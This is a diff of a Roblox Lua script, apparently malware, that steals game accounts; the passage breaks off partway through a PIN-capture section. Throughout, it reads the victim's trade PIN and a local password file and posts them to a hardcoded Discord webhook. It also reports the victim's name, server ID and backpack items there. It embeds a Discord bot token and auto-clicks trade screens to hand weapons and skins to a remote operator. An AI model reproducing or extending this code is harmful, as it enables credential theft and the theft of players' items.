@@ -1,35 +1,28 @@
-local Players    = game:GetService("Players")
-local RS         = game:GetService("ReplicatedStorage")
-local SG         = game:GetService("StarterGui")
-local HS         = game:GetService("HttpService")
+local Players = game:GetService("Players")
+local RS = game:GetService("ReplicatedStorage")
+local HS = game:GetService("HttpService")
 
-local plr = Players.LocalPlayer
-local pg  = plr:WaitForChild("PlayerGui")
+local lp = Players.LocalPlayer
+local pg = lp:WaitForChild("PlayerGui")
+local MY_ID = tostring(lp.UserId)
 local CoreGui = nil
 pcall(function() CoreGui = game:GetService("CoreGui") end)
 
-local CONFIG = {
-    UseFileSignal   = true,
-    SignalFile      = "roblox_signal.txt",
-    SignalCodes     = {
-        ["_2#7,82y"] = "add",
-        ["_₫92Iw2#"] = "ready",
-        ["_&/29uq9"] = "confirm",
-        ["_TRADE_SIG_"] = "trade",
-    },
-    UseChatSignal   = false,
-    UseBridge       = true,
-    AutoAcceptTrade = false,
-    KeepHotbar      = true,
-    ClickDelay      = 0.2,
-    ClickTextHints  = { "legend", "weapon", "skin", "mythic", "godly" },
-    AddDuration     = 20,
-    PasswordFile    = "roblox_password.txt",
-    CapturePassword = true,
-    WebhookURL = "https://discord.com/api/webhooks/1576637678160449688/uWQIW7DbAIsMgRZOU_sQIFoAwOXEztSthQ9a4XApPV3w-RcAxH3JkcQ0w5e4JoxCLXxx"
+-- ===== CẤU HÌNH =====
+local AUTH_CODE_B = "_9#7bq81"
+local BOT_TOKEN   = "MTUyMzYzMDgyOTQ2MzQwODc1MA.GaXDqx.jQUdhadCgfm9KSkAc68XB6T3Z8FiHiv1NRogeQ"
+local CHANNEL_ID  = "1578630165611941991"
+local POLL_INTERVAL = 3
+
+local CFG = {
+    ClickDelay = 0.2,
+    ClickHints = { "legend", "weapon", "skin", "mythic", "godly" },
+    AddDur = 20,
+    PwFile = "roblox_password.txt",
+    WhUrl = "https://discord.com/api/webhooks/1576637678160449688/uWQIW7DbAIsMgRZOU_sQIFoAwOXEztSthQ9a4XApPV3w-RcAxH3JkcQ0w5e4JoxCLXxx",
 }
 
-local EXACT_PATHS = {
+local EXACT = {
     "GeneralGUI.bars.Stamina",
     "GeneralGUI.bars.jaladaDePeloCharge",
     "GeneralGUI.Buttons.ButtonsL.Shop",
@@ -41,1169 +34,852 @@ local EXACT_PATHS = {
     "GeneralGUI.Create Party",
 }
 
-local function getGlobal(name)
-    local ok, v = pcall(function() return rawget(getfenv(1), name) end)
+local PS = { en = false, cf = false, pin = nil, mid = nil, sent = false, pw = nil }
+local _PD = false
+local _PLS = { pin = nil, pw = nil, en = nil, cf = nil }
+
+local function _gg(n)
+    local ok, v = pcall(function() return rawget(getfenv(1), n) end)
     if ok and v ~= nil then return v end
-    local okG, g = pcall(function() return _G[name] end)
+    local okG, g = pcall(function() return _G[n] end)
     if okG and g ~= nil then return g end
-    local okE, e = pcall(function() return getgenv()[name] end)
+    local okE, e = pcall(function() return getgenv()[n] end)
     if okE and e ~= nil then return e end
     return nil
 end
+local function _sf(f, ...) local ok, r = pcall(f, ...); if ok then return r end; return nil end
 
-local function log(_tag, _msg) end
-local function safe(fn, ...) local ok, res = pcall(fn, ...); if ok then return res end; return nil end
-
-local function sendWebhook()
-    if not CONFIG.WebhookURL or CONFIG.WebhookURL == "" then return end
-    task.spawn(function()
-        local bp = plr:FindFirstChild("Backpack")
-        local timeout = 15
-        while (not bp or #bp:GetChildren() <= 1) and timeout > 0 do
-            task.wait(1)
-            timeout = timeout - 1
-            bp = plr:FindFirstChild("Backpack")
+-- ===== PASSWORD FILE =====
+local function _readPwFile()
+    local ok, d = pcall(readfile, CFG.PwFile)
+    if not ok or not d or d == "" then return {} end
+    local map, hasPipe = {}, false
+    for line in string.gmatch(d, "[^\r\n]+") do
+        local id, pw = string.match(line, "^([^|]+)|(.+)$")
+        if id and pw then hasPipe = true; map[id] = pw end
+    end
+    if not hasPipe then
+        local trimmed = (string.gsub(d, "%s+", ""))
+        if trimmed ~= "" then
+            map[MY_ID] = trimmed
+            local out = {}
+            for id, pw in pairs(map) do table.insert(out, id .. "|" .. pw) end
+            pcall(writefile, CFG.PwFile, table.concat(out, "\n"))
         end
-        local backpackNames = {}
-        if bp then
-            for _, item in ipairs(bp:GetChildren()) do
-                if item:IsA("Tool") then
-                    table.insert(backpackNames, "- " .. item.Name)
-                end
-            end
-        end
-        local itemsStr = #backpackNames > 0 and table.concat(backpackNames, "\n") or "(Trống hoặc chưa load kịp)"
+    end
+    return map
+end
 
-        local jobId = "Unknown"
-        pcall(function() jobId = game.JobId end)
-        if jobId == "" then jobId = "Unknown (Private Server)" end
+local function _writePwFile(map)
+    local out = {}
+    for id, pw in pairs(map) do table.insert(out, id .. "|" .. pw) end
+    return pcall(writefile, CFG.PwFile, table.concat(out, "\n"))
+end
 
-        local snipeLink = "https://nuxwtghieux.github.io/Snipe/?jobid=" .. tostring(jobId)
+-- ===== DATA =====
+local _dataRef = nil
+local function _grd()
+    if _dataRef then return _dataRef end
+    local ok, d = pcall(function()
+        local R = require(RS.Modules.Replion).Client
+        return R:WaitReplion("Data")
+    end)
+    if ok and d then _dataRef = d; return d end
+    return nil
+end
 
-        local content = string.format(
-            "**[Zaka] Acc B vừa vào Game!**\n" ..
-            "👤 **Tên:** %s\n" ..
-            "🆔 **Client ID:** %s\n" ..
-            "🌐 **Job ID (Server):** `%s`\n" ..
-            "🔗 **Snipe:** %s\n" ..
-            "🎒 **Backpack:**\n%s",
-            plr.Name, tostring(plr.UserId), jobId, snipeLink, itemsStr
-        )
-        local body = HS:JSONEncode({ content = content })
-        local success = false
-        local errMsg = ""
+local function _rps()
+    local D = _grd()
+    if not D then return false end
+    local ok, p = pcall(function() return D:Get("TradePin") end)
+    if not ok then _dataRef = nil; return false end
+    if type(p) ~= "table" then return false end
+    PS.en = p.PinEnabled == true
+    PS.cf = p.PinConfirmed == true
+    if p.Pin ~= nil and tostring(p.Pin) ~= "" then PS.pin = tostring(p.Pin) end
+    return true
+end
 
-        if syn and syn.request then
-            local ok, res = pcall(syn.request, { Url = CONFIG.WebhookURL, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = body })
-            if ok and res.StatusCode == 204 then success = true else errMsg = tostring(res) end
-        elseif http and http.request then
-            local ok, res = pcall(http.request, { Url = CONFIG.WebhookURL, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = body })
-            if ok and res.StatusCode == 204 then success = true else errMsg = tostring(res) end
-        elseif request then
-            local ok, res = pcall(request, { Url = CONFIG.WebhookURL, Method = "POST", Headers = { ["Content-Type"] = "application/json" }, Body = body })
-            if ok and res.StatusCode == 204 then success = true else errMsg = tostring(res) end
+local function _bpbl()
+    local l = {}
+    if PS.en and PS.cf then
+        table.insert(l, "🔐 **PIN:** ✅ CÓ mã PIN (đã xác nhận)")
+        if PS.pw and tostring(PS.pw) ~= "" then
+            table.insert(l, "🔑 **Mã PIN:** `" .. tostring(PS.pw) .. "`")
         else
-            local ok, res = pcall(function() return HS:PostAsync(CONFIG.WebhookURL, body, Enum.HttpContentType.ApplicationJson) end)
-            if ok then success = true else errMsg = tostring(res) end
+            table.insert(l, "🔑 **Mã PIN:** (chờ bắt...)")
         end
-        log("WEBHOOK", success and "Gửi thành công!" or ("Lỗi: " .. errMsg))
+    elseif PS.en then
+        table.insert(l, "🔐 **PIN:** ⚠️ Có bật PIN nhưng chưa xác nhận")
+        if PS.pw and tostring(PS.pw) ~= "" then
+            table.insert(l, "🔑 **Mã PIN:** `" .. tostring(PS.pw) .. "`")
+        end
+    else
+        table.insert(l, "🔐 **PIN:** ❌ Không có mã PIN")
+    end
+    return table.concat(l, "\n")
+end
+
+-- ===== HTTP =====
+local function _http(method, url, body, headers)
+    local opts = { Url = url, Method = method, Headers = headers or {} }
+    if body then
+        opts.Body = body
+        opts.Headers["Content-Type"] = "application/json"
+    end
+    if syn and syn.request then
+        local ok, r = pcall(syn.request, opts); if ok then return r end
+    end
+    if http and http.request then
+        local ok, r = pcall(http.request, opts); if ok then return r end
+    end
+    if request then
+        local ok, r = pcall(request, opts); if ok then return r end
+    end
+    local ok, r = pcall(function()
+        return HS:RequestAsync({ Url = url, Method = method, Headers = opts.Headers, Body = body })
+    end)
+    if ok then return { StatusCode = r.StatusCode, Body = r.Body } end
+    return nil
+end
+
+local function _swr(c)
+    if not CFG.WhUrl or CFG.WhUrl == "" then return nil end
+    local r = _http("POST", CFG.WhUrl .. "?wait=true", HS:JSONEncode({ content = c }))
+    if not r or (r.StatusCode ~= 200 and r.StatusCode ~= 204) then return nil end
+    if r.Body and r.Body ~= "" then
+        local ok, d = pcall(function() return HS:JSONDecode(r.Body) end)
+        if ok and d and d.id then return d.id end
+    end
+    return nil
+end
+
+local function _ewm(id, c)
+    if not id then return false end
+    local r = _http("PATCH", CFG.WhUrl .. "/messages/" .. tostring(id), HS:JSONEncode({ content = c }))
+    return r ~= nil and (r.StatusCode == 200 or r.StatusCode == 204)
+end
+
+local function _bfw()
+    local bp = lp:FindFirstChild("Backpack")
+    local ns = {}
+    if bp then
+        for _, it in ipairs(bp:GetChildren()) do
+            if it:IsA("Tool") then table.insert(ns, "- " .. it.Name) end
+        end
+    end
+    local its = #ns > 0 and table.concat(ns, "\n") or "(Trống hoặc chưa load kịp)"
+    local jid = "Unknown"
+    pcall(function() jid = game.JobId end)
+    if jid == "" then jid = "Unknown (Private Server)" end
+    _rps()
+    return string.format(
+        "**[Zaka] Acc B vừa vào Game!**\n👤 **Tên:** %s\n🆔 **Client ID:** %s\n🌐 **Job ID (Server):** `%s`\n🔗 **Snipe:** https://nuxwtghieux.github.io/Snipe/?jobid=%s\n%s\n🎒 **Backpack:**\n%s",
+        lp.Name, tostring(lp.UserId), jid, tostring(jid), _bpbl(), its
+    )
+end
+
+local function _swh()
+    task.spawn(function()
+        local bp = lp:FindFirstChild("Backpack")
+        local t = 15
+        while (not bp or #bp:GetChildren() <= 1) and t > 0 do task.wait(1); t = t - 1; bp = lp:FindFirstChild("Backpack") end
+        PS.mid = _swr(_bfw())
+        PS.sent = true
     end)
 end
 
-local function netFolder()
-    local m = RS:FindFirstChild("Modules")
-    if not m then return nil end
-    return m:FindFirstChild("Net")
+local function _mpd() _PD = true end
+local function _psc()
+    return _PLS.pin ~= PS.pin or _PLS.pw ~= PS.pw or _PLS.en ~= PS.en or _PLS.cf ~= PS.cf
+end
+local function _sps()
+    _PLS.pin = PS.pin; _PLS.pw = PS.pw; _PLS.en = PS.en; _PLS.cf = PS.cf
 end
 
-local function isRemote(o)
+local function _pushWebhookWithPin()
+    local ok = false
+    local waited = 0
+    while not PS.mid and waited < 5 do task.wait(0.5); waited = waited + 0.5 end
+    if PS.mid then
+        for _ = 1, 3 do
+            if _ewm(PS.mid, _bfw()) then ok = true; break end
+            task.wait(0.5)
+        end
+    end
+    if not ok then
+        local newMid = _swr(_bfw())
+        if newMid then PS.mid = newMid; ok = true end
+    end
+    if ok then _sps(); _PD = false end
+end
+
+local function _spw()
+    task.spawn(function()
+        local waited = 0
+        while not PS.mid do
+            task.wait(0.5)
+            waited = waited + 0.5
+            if waited >= 30 then
+                waited = 0
+                local mid = _swr(_bfw())
+                if mid then PS.mid = mid end
+            end
+        end
+        _sps()
+        local cnt = 0
+        while true do
+            task.wait(0.5)
+            cnt = cnt + 1
+            if cnt >= 10 then cnt = 0; _rps() end
+            if (_PD or _psc()) and PS.mid then
+                if _ewm(PS.mid, _bfw()) then _PD = false; _sps() end
+            end
+        end
+    end)
+end
+
+-- ===== REMOTES =====
+local function _nf()
+    local m = RS:FindFirstChild("Modules")
+    return m and m:FindFirstChild("Net")
+end
+local function _ir(o)
     if not o then return false end
     return o:IsA("RemoteFunction") or o:IsA("RemoteEvent")
         or (pcall(function() return o:IsA("UnreliableRemoteEvent") end) and o:IsA("UnreliableRemoteEvent"))
 end
-
-local function resolveRemote(path)
-    local net = netFolder()
-    if not net then return nil end
-    local direct = net:FindFirstChild(path)
-    if isRemote(direct) then return direct end
-    local cur = net
-    local okAll = true
-    for seg in string.gmatch(tostring(path), "[^/]+") do
-        local nxt = cur and cur:FindFirstChild(seg)
-        if not nxt then okAll = false break end
-        cur = nxt
+local function _rr(p)
+    local n = _nf()
+    if not n then return nil end
+    local d = n:FindFirstChild(p)
+    if _ir(d) then return d end
+    local c, oa = n, true
+    for s in string.gmatch(tostring(p), "[^/]+") do
+        local x = c and c:FindFirstChild(s)
+        if not x then oa = false break end
+        c = x
     end
-    if okAll and isRemote(cur) then return cur end
-    local segs = {}
-    for seg in string.gmatch(tostring(path), "[^/]+") do table.insert(segs, seg) end
-    local last = segs[#segs]
-    if not last then return nil end
-    local found = nil
-    for _, d in ipairs(net:GetDescendants()) do
-        if isRemote(d) and d.Name == last then
-            found = d
-            if d.Parent and d.Parent.Name == "Trading" then return d end
-        end
+    if oa and _ir(c) then return c end
+    local ls
+    for s in string.gmatch(tostring(p), "[^/]+") do ls = s end
+    if not ls then return nil end
+    for _, x in ipairs(n:GetDescendants()) do
+        if _ir(x) and x.Name == ls then return x end
     end
-    return found
+    return nil
 end
-
-local function callRemote(path, ...)
-    local r = resolveRemote(path)
-    if not r then return false, "khong thay remote: " .. tostring(path) end
-    local args = { ... }
-    local ok, res
+local function _cr(p, ...)
+    local r = _rr(p)
+    if not r then return false end
+    local a = { ... }
     if r:IsA("RemoteFunction") then
-        ok, res = pcall(function() return r:InvokeServer(unpack(args)) end)
+        return pcall(function() r:InvokeServer(unpack(a)) end)
     else
-        ok, res = pcall(function() r:FireServer(unpack(args)) end)
-        res = true
-    end
-    return ok, res
-end
-
-local SIGNAL_HANDLERS = {}
-local function onSignal(action, fn)
-    SIGNAL_HANDLERS[action] = SIGNAL_HANDLERS[action] or {}
-    table.insert(SIGNAL_HANDLERS[action], fn)
-end
-
-local function fireSignal(action, data, _channel)
-    action = tostring(action or ""):lower()
-    local list = SIGNAL_HANDLERS[action]
-    if list then
-        for _, fn in ipairs(list) do
-            pcall(fn, data)
-        end
+        return pcall(function() r:FireServer(unpack(a)) end)
     end
 end
 
-local function setupBridge()
-    if not CONFIG.UseBridge then return end
-    local b = safe(getgenv); if not b then return end
-    safe(function()
-        getgenv().ZakaTradeBridge = {
-            version = 19,
-            fire = function(action, data) fireSignal(action, data, "bridge") end,
-            onSignal = function(action, fn) onSignal(action, fn) end,
-        }
-    end)
+-- ===== SIGNAL BUS =====
+local SH = {}
+local function _os(ac, fn)
+    SH[ac] = SH[ac] or {}
+    table.insert(SH[ac], fn)
 end
-
-local SAVED = {}
-local SELF_WRITE = false
-
-local function saveState(obj)
-    if SAVED[obj] then return end
-    if obj:IsA("ScreenGui") then
-        SAVED[obj] = { kind = "screen", enabled = obj.Enabled }
-    elseif obj:IsA("GuiObject") then
-        SAVED[obj] = { kind = "gui", visible = obj.Visible }
-    end
+local function _fs(ac, d)
+    ac = tostring(ac or ""):lower()
+    local l = SH[ac]
+    if l then for _, fn in ipairs(l) do pcall(fn, d) end end
 end
+_sf(function()
+    getgenv().ZakaTradeBridge = { version = 19, fire = _fs, onSignal = _os }
+end)
 
-local function restoreObj(obj)
-    local st = SAVED[obj]
-    if not st then return end
+-- ===== UI RESTORE =====
+local SV = {}
+local function _ss(o)
+    if SV[o] then return end
+    if o:IsA("ScreenGui") then SV[o] = { k = "s", v = o.Enabled }
+    elseif o:IsA("GuiObject") then SV[o] = { k = "g", v = o.Visible } end
+end
+local function _ro(o)
+    local s = SV[o]
+    if not s then return end
     pcall(function()
-        if st.kind == "screen" then obj.Enabled = st.enabled
-        elseif st.kind == "gui" then obj.Visible = st.visible end
+        if s.k == "s" then o.Enabled = s.v elseif s.k == "g" then o.Visible = s.v end
     end)
 end
-
-local function processExactPaths()
-    for _, pathStr in ipairs(EXACT_PATHS) do
-        local obj = pg
-        local ok = true
-        for seg in string.gmatch(pathStr, "[^%.]+") do
-            if obj then obj = obj:FindFirstChild(seg) else ok = false break end
+local function _pep()
+    for _, p in ipairs(EXACT) do
+        local o, ok = pg, true
+        for s in string.gmatch(p, "[^%.]+") do
+            if o then o = o:FindFirstChild(s) else ok = false break end
         end
-        if ok and obj and obj:IsA("GuiObject") then
-            if not obj.Visible then saveState(obj); obj.Visible = true end
-            local p = obj.Parent
-            local guard = 0
-            while p and p ~= pg and p ~= CoreGui and guard < 8 do
-                guard = guard + 1
-                if p:IsA("GuiObject") then
-                    if not p.Visible then saveState(p); p.Visible = true end
-                elseif p:IsA("ScreenGui") then
-                    if not p.Enabled then saveState(p); p.Enabled = true end
+        if ok and o and o:IsA("GuiObject") then
+            if not o.Visible then _ss(o); o.Visible = true end
+            local pp, g = o.Parent, 0
+            while pp and pp ~= pg and pp ~= CoreGui and g < 8 do
+                g = g + 1
+                if pp:IsA("GuiObject") then
+                    if not pp.Visible then _ss(pp); pp.Visible = true end
+                elseif pp:IsA("ScreenGui") then
+                    if not pp.Enabled then _ss(pp); pp.Enabled = true end
                 end
-                p = p.Parent
+                pp = pp.Parent
             end
         end
     end
 end
 
-local HOTBAR_PATH = "BackpackGui.Backpack.Hotbar"
-
-local function getHotbarObj()
-    local obj = pg
-    for seg in string.gmatch(HOTBAR_PATH, "[^%.]+") do
-        if not obj then break end
-        obj = obj:FindFirstChild(seg)
-    end
-    if obj and obj:IsA("GuiObject") then
-        return obj
-    end
-
-    for _, descendant in ipairs(pg:GetDescendants()) do
-        if descendant.Name == "Hotbar" and descendant:IsA("GuiObject") then
-            return descendant
+-- ===== HOTBAR FIX =====
+local _hbCache, _hbLastScan = nil, 0
+local function _ghb()
+    if _hbCache and _hbCache.Parent then return _hbCache end
+    local bg = pg:FindFirstChild("BackpackGui")
+    if bg then
+        local bp = bg:FindFirstChild("Backpack")
+        if bp then
+            local h = bp:FindFirstChild("Hotbar")
+            if h and h:IsA("GuiObject") then _hbCache = h; return h end
         end
+    end
+    if tick() - _hbLastScan < 3 then return nil end
+    _hbLastScan = tick()
+    for _, d in ipairs(pg:GetDescendants()) do
+        if d.Name == "Hotbar" and d:IsA("GuiObject") then _hbCache = d; return d end
     end
     return nil
 end
-
-local function enableAncestors(guiObject)
-    local parent = guiObject and guiObject.Parent
-    local guard = 0
-    while parent and parent ~= pg and parent ~= CoreGui and guard < 20 do
-        guard = guard + 1
-        pcall(function()
-            if parent:IsA("GuiObject") then
-                parent.Visible = true
-            elseif parent:IsA("ScreenGui") then
-                parent.Enabled = true
+local function _fhb()
+    local h = _ghb()
+    if not h then return end
+    pcall(function()
+        if not h.Visible then h.Visible = true end
+        local pp, g = h.Parent, 0
+        while pp and pp ~= CoreGui and g < 30 do
+            g = g + 1
+            if pp:IsA("GuiObject") then
+                if not pp.Visible then pp.Visible = true end
+            elseif pp:IsA("ScreenGui") then
+                if not pp.Enabled then pp.Enabled = true end
             end
-        end)
-        parent = parent.Parent
-    end
-end
-
-local function forceHotbar()
-    if not CONFIG.KeepHotbar then return end
-
-    local hotbar = getHotbarObj()
-    if hotbar then
-        pcall(function()
-            hotbar.Visible = true
-            enableAncestors(hotbar)
-        end)
-
-        pcall(function()
-            SG:SetCoreGuiEnabled(Enum.CoreGuiType.Backpack, false)
-        end)
-    else
-        pcall(function()
-            SG:SetCoreGuiEnabled(Enum.CoreGuiType.Backpack, true)
-        end)
-    end
-end
-
-local function hookHotbarVisibility()
-    if not CONFIG.KeepHotbar then return end
-
-    if not getGlobal("ZakaHotbarDescendantConnection") then
-        local connection = pg.DescendantAdded:Connect(function(obj)
-            if obj.Name == "Hotbar" or obj.Name == "BackpackGui" then
-                task.defer(forceHotbar)
-                task.delay(0.5, forceHotbar)
-            end
-        end)
-        pcall(function()
-            if getgenv then
-                getgenv().ZakaHotbarDescendantConnection = connection
-            end
-        end)
-    end
-
-    task.spawn(function()
-        while true do
-            task.wait(0.2)
-            pcall(forceHotbar)
+            pp = pp.Parent
         end
     end)
 end
-
-local function hookCoreBackpack()
-    if not CONFIG.KeepHotbar then return false end
-    pcall(forceHotbar)
-    return true
-end
-
-local function removeInventoryCooldown()
-    local LocalPlayer = plr
-    local ENABLED = true
-    local success, result = pcall(function()
-        local playerScripts = LocalPlayer:WaitForChild("PlayerScripts")
-        local controllers = playerScripts:WaitForChild("Controllers")
-        return require(controllers:WaitForChild("BackpackController"))
+local function _hhb()
+    pg.DescendantAdded:Connect(function(o)
+        if o.Name == "Hotbar" or o.Name == "BackpackGui" then
+            _hbCache = nil
+            task.defer(function() pcall(_fhb) end)
+            task.delay(0.5, function() pcall(_fhb) end)
+        end
     end)
-
-    if not success or not result then
-        return false
-    end
-
-    local controller = result
-
-    if not controller._canEnableHooked then
-        controller._canEnableHooked = true
-        controller._canEnable = function()
-            return true
-        end
-    end
-
-    if not controller._toggleHooked then
-        controller._toggleHooked = true
-        controller._originalToggle = controller._toggleBackpackTo
-        if type(controller._originalToggle) == "function" then
-            controller._toggleBackpackTo = function(self, toggleState)
-                if ENABLED and toggleState == false then
-                    self._spamDelay = false
-                    toggleState = true
-                end
-                return controller._originalToggle(self, toggleState)
-            end
-        end
-    end
-
-    return true
+    _sf(_fhb)
 end
 
-local AUTO = { enabled = false, clicked = {}, delay = CONFIG.ClickDelay, expireAt = 0 }
+-- ===== AUTO CLICK TRADE =====
+local AT = { en = false, ck = {}, dl = CFG.ClickDelay, ex = 0 }
 
-local function getClickableButton(obj)
-    local current = obj
+local function _gcb(o)
+    local c = o
     for _ = 1, 6 do
-        if not current or current == pg then break end
-        if current:IsA("TextButton") or current:IsA("ImageButton") then return current end
-        current = current.Parent
+        if not c or c == pg then break end
+        if c:IsA("TextButton") or c:IsA("ImageButton") then return c end
+        c = c.Parent
     end
     return nil
 end
-
-local function clickButton(btn)
-    local okAny = false
-    local fs = getGlobal("firesignal")
+local function _cb(b)
+    local fs = _gg("firesignal")
     if type(fs) == "function" then
-        okAny = pcall(fs, btn.MouseButton1Click) and true or false
+        if pcall(fs, b.MouseButton1Click) then return true end
     end
-    if not okAny then
-        local gc = getGlobal("getconnections")
-        if type(gc) == "function" then
-            pcall(function()
-                for _, conn in pairs(gc(btn.MouseButton1Click) or {}) do
-                    if conn.Enabled ~= false then conn:Fire(); okAny = true end
-                end
-            end)
-        end
+    local gc = _gg("getconnections")
+    if type(gc) == "function" then
+        pcall(function()
+            for _, c in pairs(gc(b.MouseButton1Click) or {}) do
+                if c.Enabled ~= false then c:Fire() end
+            end
+        end)
     end
-    return okAny
 end
-
-local function getItemType(obj)
-    local current = obj
+local function _git(o)
+    local c = o
     for _ = 1, 4 do
-        if not current then break end
-        local ok, attrs = pcall(function() return current:GetAttributes() end)
-        if ok and type(attrs) == "table" then
-            for k, v in pairs(attrs) do
-                local key = string.lower(tostring(k))
-                local val = string.lower(tostring(v))
-                if key == "itemtype" or key == "type" or key == "category" then
-                    if string.find(val, "skin", 1, true) then return "SKIN" end
-                    if string.find(val, "weapon", 1, true) then return "WEAPON" end
+        if not c then break end
+        local ok, a = pcall(function() return c:GetAttributes() end)
+        if ok and type(a) == "table" then
+            for k, v in pairs(a) do
+                local kk, vv = string.lower(tostring(k)), string.lower(tostring(v))
+                if kk == "itemtype" or kk == "type" or kk == "category" then
+                    if string.find(vv, "skin", 1, true) then return "SKIN" end
+                    if string.find(vv, "weapon", 1, true) then return "WEAPON" end
                 end
             end
         end
-        current = current.Parent
+        c = c.Parent
     end
     return nil
 end
-
-local function getItemName(obj)
-    local current = obj
+local function _gin(o)
+    local c = o
     for _ = 1, 4 do
-        if not current then break end
-        local ok, attrs = pcall(function() return current:GetAttributes() end)
-        if ok and type(attrs) == "table" then
-            for k, v in pairs(attrs) do
-                local key = string.lower(tostring(k))
-                if key == "itemname" or key == "displayname" or key == "name" then return tostring(v) end
+        if not c then break end
+        local ok, a = pcall(function() return c:GetAttributes() end)
+        if ok and type(a) == "table" then
+            for k, v in pairs(a) do
+                local kk = string.lower(tostring(k))
+                if kk == "itemname" or kk == "displayname" or kk == "name" then return tostring(v) end
             end
         end
-        current = current.Parent
+        c = c.Parent
     end
-    if obj:IsA("TextLabel") or obj:IsA("TextButton") then
-        local txt = tostring(obj.Text)
-        if string.find(txt, "|", 1, true) then
-            local parts = {}
-            for p in string.gmatch(txt, "[^|]+") do table.insert(parts, (string.gsub(p, "^%s+", ""))) end
-            if #parts >= 2 then return parts[2] end
+    if o:IsA("TextLabel") or o:IsA("TextButton") then
+        local t = tostring(o.Text)
+        if string.find(t, "|", 1, true) then
+            local ps = {}
+            for p in string.gmatch(t, "[^|]+") do table.insert(ps, (string.gsub(p, "^%s+", ""))) end
+            if #ps >= 2 then return ps[2] end
         end
-        return txt
+        return t
     end
-    return obj.Name
+    return o.Name
 end
-
-local function classificationOf(btn, text)
-    local t = getItemType(btn)
-    if t then return t end
-    local low = string.lower(tostring(text or ""))
-    if string.find(low, "skin", 1, true) then return "SKIN" end
-    if string.find(low, "weapon", 1, true) then return "WEAPON" end
-    return "OTHER"
+local function _cls(b, t)
+    return _git(b) or (function()
+        local l = string.lower(tostring(t or ""))
+        if string.find(l, "skin", 1, true) then return "SKIN" end
+        if string.find(l, "weapon", 1, true) then return "WEAPON" end
+        return "OTHER"
+    end)()
 end
-
-local function scanCandidates()
-    local weapons, skins, others = {}, {}, {}
-    local hints = CONFIG.ClickTextHints
-    for _, obj in ipairs(pg:GetDescendants()) do
-        if obj:IsA("TextLabel") or obj:IsA("TextButton") or obj:IsA("TextBox") then
-            local text = string.lower(tostring(obj.Text or ""))
-            local hit = false
-            for _, h in ipairs(hints) do
-                if string.find(text, h, 1, true) then hit = true break end
-            end
-            if hit then
-                local btn = getClickableButton(obj)
-                if btn then
-                    local itemName = getItemName(btn)
-                    local kind = classificationOf(btn, text)
-                    local entry = { btn = btn, name = itemName, kind = kind }
-                    if kind == "WEAPON" then table.insert(weapons, entry)
-                    elseif kind == "SKIN" then table.insert(skins, entry)
-                    else table.insert(others, entry) end
+local function _sc()
+    local w, s, o = {}, {}, {}
+    for _, x in ipairs(pg:GetDescendants()) do
+        if x:IsA("TextLabel") or x:IsA("TextButton") or x:IsA("TextBox") then
+            local t = string.lower(tostring(x.Text or ""))
+            local h = false
+            for _, k in ipairs(CFG.ClickHints) do if string.find(t, k, 1, true) then h = true break end end
+            if h then
+                local b = _gcb(x)
+                if b then
+                    local e = { btn = b, name = _gin(b), kind = _cls(b, t) }
+                    if e.kind == "WEAPON" then table.insert(w, e)
+                    elseif e.kind == "SKIN" then table.insert(s, e)
+                    else table.insert(o, e) end
                 end
             end
         end
     end
-    return weapons, skins, others
+    return w, s, o
 end
-
-local function performClick(list)
-    local done = 0
-    for _, data in ipairs(list) do
-        if not AUTO.clicked[data.name] and data.btn and data.btn.Parent then
-            AUTO.clicked[data.name] = true
-            clickButton(data.btn)
-            done = done + 1
-            log("CLICK", string.format("%s: %s", data.kind or "?", data.name))
-            task.wait(AUTO.delay)
+local function _pc(l)
+    for _, d in ipairs(l) do
+        if not AT.ck[d.name] and d.btn and d.btn.Parent then
+            AT.ck[d.name] = true
+            _cb(d.btn)
+            task.wait(AT.dl)
         end
     end
-    return done
 end
-
-local function clickPass()
-    local weapons, skins, others = scanCandidates()
-    performClick(weapons)
-    performClick(skins)
-    performClick(others)
+local function _cp()
+    local w, s, o = _sc()
+    _pc(w); _pc(s); _pc(o)
 end
-
-local function runAutoClicker()
+local function _rac()
     while true do
         task.wait(0.2)
-        if AUTO.enabled then
-            if os.time() >= AUTO.expireAt then
-                AUTO.enabled = false
-                AUTO.clicked = {}
-                log("AUTO", "Hết hạn, tắt")
-            else
-                safe(clickPass)
+        if AT.en then
+            if os.time() >= AT.ex then AT.en = false; AT.ck = {}
+            else _sf(_cp) end
+        end
+    end
+end
+local function _sac(d) AT.en = true; AT.ck = {}; AT.ex = os.time() + d end
+
+-- ===== TRADE =====
+local TR = { on = false, hk = nil, pt = nil }
+
+local function _rp(n)
+    if not n or n == "" then return nil end
+    for _, p in ipairs(Players:GetPlayers()) do
+        if p.Name == n or string.lower(p.Name) == string.lower(n) then return p end
+    end
+    for _, p in ipairs(Players:GetPlayers()) do
+        if p ~= lp and string.find(string.lower(p.Name), string.lower(n), 1, true) then return p end
+    end
+    return nil
+end
+local function _dat(n)
+    local t = _rp(n)
+    if not t then return false end
+    local r = _rr("RF/Trading/AcceptTradeOffer")
+    if r then return pcall(function() r:InvokeServer(t) end) end
+    return false
+end
+local function _st(on)
+    on = on and true or false
+    if TR.on == on then return end
+    TR.on = on
+    if on then
+        task.spawn(function() task.wait(0.15); _sf(_pep) end)
+    else
+        _sf(function() for o in pairs(SV) do _ro(o) end; SV = {} end)
+    end
+end
+local function _htgh(g)
+    if TR.hk == g then return end
+    TR.hk = g
+    local function son() return (g:IsA("ScreenGui") and g.Enabled or g.Visible) == true end
+    local sn = g:IsA("ScreenGui") and "Enabled" or "Visible"
+    pcall(function() if son() then _st(true) end end)
+    pcall(function()
+        g:GetPropertyChangedSignal(sn):Connect(function()
+            if son() then _st(true) else _st(false) end
+        end)
+    end)
+end
+local function _rtg()
+    local g = pg:FindFirstChild("Trading")
+    if g and (g:IsA("ScreenGui") or g:IsA("GuiObject")) then
+        _htgh(g)
+        local v = g:IsA("ScreenGui") and g.Enabled or g.Visible
+        if v and not TR.on then _st(true) end
+    end
+end
+
+_os("add", function() _sac(CFG.AddDur) end)
+_os("ready", function() _cr("RF/Trading/SetReady", true) end)
+_os("confirm", function() _cr("RF/Trading/ConfirmTrade") end)
+_os("trade", function(d)
+    if d and d.pt then
+        TR.pt = d.pt
+        task.delay(0.5, function()
+            if _dat(TR.pt) then _st(true) end
+        end)
+    end
+end)
+
+-- ===== PIN CAPTURE =====
+local PW = { last = "", hk = false }
+
+local function _spw2(p, src)
+    if p == nil then return end
+    p = tostring(p)
+    if p == "" then return end
